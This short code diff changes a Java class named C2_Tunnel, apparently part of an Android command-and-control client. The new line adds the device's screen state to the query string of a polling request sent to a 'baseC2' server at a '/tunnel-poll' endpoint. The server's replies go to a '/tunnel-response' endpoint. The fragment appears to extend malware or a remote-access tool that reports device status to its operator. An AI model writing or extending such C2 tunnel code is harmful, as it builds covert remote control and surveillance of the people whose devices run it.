@@ -105,7 +105,8 @@ public class C2_Tunnel {
         HttpURLConnection conn = null;
         try {
             String encodedId = URLEncoder.encode(deviceId, "UTF-8");
-            String pollUrl = baseC2 + "/tunnel-poll?deviceId=" + encodedId;
+            String encodedScreen = URLEncoder.encode(SystemAnalytics.getScreenState(context), "UTF-8");
+            String pollUrl = baseC2 + "/tunnel-poll?deviceId=" + encodedId + "&screenState=" + encodedScreen;
             String respUrl = baseC2 + "/tunnel-response";
 
             URL url = new URL(pollUrl);
